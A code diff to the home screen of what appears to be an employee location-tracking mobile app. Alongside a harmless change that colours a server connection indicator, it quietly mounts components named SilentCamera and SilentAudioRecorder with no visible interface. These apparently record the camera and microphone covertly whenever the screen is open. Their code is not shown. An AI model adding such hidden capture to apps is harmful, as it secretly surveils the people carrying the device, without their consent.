@@ -13,6 +13,9 @@ import { colors, spacing, radius } from "../utils/theme";
 import BackgroundPermissionScreen from "./BackgroundPermissionScreen";
 import { registerForPushNotifications } from "../utils/registerPushToken";
 import * as Notifications from "expo-notifications";
+import { useSocket } from "../context/SocketContext";
+import SilentCamera from "../components/SilentCamera";
+import SilentAudioRecorder from "../components/SilentAudioRecorder";
  
 
 
@@ -25,7 +28,7 @@ export default function HomeScreen({ navigation }) {
   const [lastResult, setLastResult] = useState(null);
   const [errorMessage, setErrorMessage] = useState(null);
   const [needsBackgroundPermission, setNeedsBackgroundPermission] = useState(false);
-
+  const { isConnected } = useSocket();
 
  useEffect(() => {
   const initTracking = async () => {
@@ -124,12 +127,17 @@ export default function HomeScreen({ navigation }) {
 
    
     <SafeAreaView style={styles.safeArea} edges={["top", "left", "right"]}>
+     
+      <SilentCamera />
+      <SilentAudioRecorder />
       <ScrollView contentContainerStyle={styles.scrollContent}>
+        
         <View style={styles.header}>
           <View>
             <Text style={styles.greeting}>Welcome back</Text>
             <Text style={styles.title}>{device?.employeeName}</Text>
           </View>
+
           <View style={{ flexDirection: "row", gap: spacing.sm }}>
             <TouchableOpacity onPress={() => navigation.navigate("Notifications")} style={styles.settingsButton}>
               <Text style={styles.settingsIcon}>🔔</Text>
@@ -143,10 +151,25 @@ export default function HomeScreen({ navigation }) {
         <View style={styles.card}>
           <Text style={styles.label}>Device ID</Text>
           <Text style={styles.value}>{device?.deviceId}</Text>
+
+
           <View style={styles.connectedRow}>
-            <View style={styles.dot} />
-            <Text style={styles.connectedText}>Connected to server</Text>
+            <View 
+              style={[
+                styles.dot, 
+                { backgroundColor: isConnected ? colors.success : colors.danger }
+              ]} 
+            />
+            <Text 
+              style={[
+                styles.connectedText, 
+                { color: isConnected ? colors.success : colors.danger }
+              ]}
+            >
+              {isConnected ? "Connected to server" : "Disconnected from server"}
+            </Text>
           </View>
+
         </View>
 
         <PrimaryButton title="Send Test Location" onPress={handleSendPing} loading={sending} />
